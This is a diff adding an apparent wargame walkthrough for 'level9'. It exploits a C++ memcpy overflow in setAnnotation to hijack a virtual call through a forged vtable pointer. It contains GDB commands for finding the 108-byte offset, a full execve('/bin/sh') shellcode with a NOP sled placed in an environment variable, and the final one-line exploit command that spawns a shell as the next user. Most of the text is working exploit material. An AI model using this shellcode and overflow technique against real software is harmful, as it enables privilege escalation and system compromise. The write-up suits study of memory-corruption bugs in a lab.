@@ -1,0 +1,73 @@
+========================================
+level9 walkthrough
+========================================
+Goal: C++. The memcpy in setAnnotation overflows into the adjacent object B, then the final
+      virtual call call *(*B) is hijacked to jump to shellcode in an env var.
+Bug:  memcpy in setAnnotation has no length bound. Two 108-byte objects sit adjacent.
+Offset: 108 / value placed at B's first field: 0x0804a00c / offset 0: shellcode address
+
+NOTE: input comes from argv[1] (argument). Pass it with $() .
+
+
+-- STEP 1: Identify C++ and read the flow --
+[GDB]
+gdb level9
+pdisas main
+c++filt _Znwj
+info function
+Note: _Znwj = operator new -> C++. Two 108-byte (0x6c) objects via new.
+      setAnnotation(argv[1]) copies via memcpy. The tail is: eax=B; eax=*B; edx=*eax; call edx.
+      = object -> vtable -> function pointer -> call (virtual call). memcpy can overflow.
+
+
+-- STEP 2: Find the offset (108) --
+[GDB]
+r 'AAAABBBBCCCCDDDDEEEEFFFFGGGGHHHHIIIIJJJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRRSSSSTTTTUUUUVVVVWWWWXXXXYYYYZZZZaaaabbbbccccddddeeeeffffgggghhhhiiiijjjjkkkkllllmmmmnnnnooooppppqqqqrrrrssssttttuuuuvvvvwwwwxxxxyyyyzzzz'
+i r
+Note: crash at main+142 with eax = 0x62626262 ("bbbb").
+
+[shell]
+./get_offset.py 62626262
+Note: offset = 108 (= the first field of the adjacent object B).
+
+
+-- STEP 3: Trace the two dereferences (optional) --
+[GDB]
+b *main+136
+r ... (same pattern as argv[1])
+si
+x/x $eax
+Note: offset-0 value lands at 0x804a00c; offset-108 value lands at B's first field (0x804a078).
+      Plan: *B = 0x0804a00c, *(0x0804a00c) = shellcode address, call jumps there.
+
+
+-- STEP 4: Put the shellcode in an env var and find its address --
+[shell]
+env -i payload=$(python -c 'print "\x90"*1000+"\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff/bin/sh"') gdb level9
+[GDB]
+b main
+r
+x/200s environ
+Note: pick an address well inside the NOP sled, e.g. 0xbffffc63.
+      (If it shifts, re-pick. The NOP sled absorbs small drift, so choose a middle address.)
+
+
+-- STEP 5: Final payload --
+[shell]
+env -i payload=$(python -c 'print "\x90"*1000+"\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff/bin/sh"') ./level9 $(python -c 'print "\x63\xfc\xff\xbf"+"B"*104+"\x0c\xa0\x04\x08"')
+whoami
+Note: offset0 = shellcode address (0xbffffc63, LE), B*104, offset108 = 0x0804a00c (LE).
+      Call chain:
+        eax = B
+        eax = *B            = 0x0804a00c        (the offset-108 value)
+        edx = *(0x0804a00c) = shellcode address  (the offset-0 value)
+        call edx            -> NOP sled -> shellcode
+      whoami -> bonus0.
+
+Shellcode:
+  \xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff/bin/sh
+  = standard execve("/bin/sh") shellcode (JMP-CALL-POP, null-free).
+
+One-liner: "memcpy overflows into the adjacent object B, and I hijack the virtual call call *(*B).
+            Offset 108 holds 0x0804a00c and offset 0 holds the shellcode address, so the two
+            dereferences lead to the env-var shellcode -> bonus0 shell."
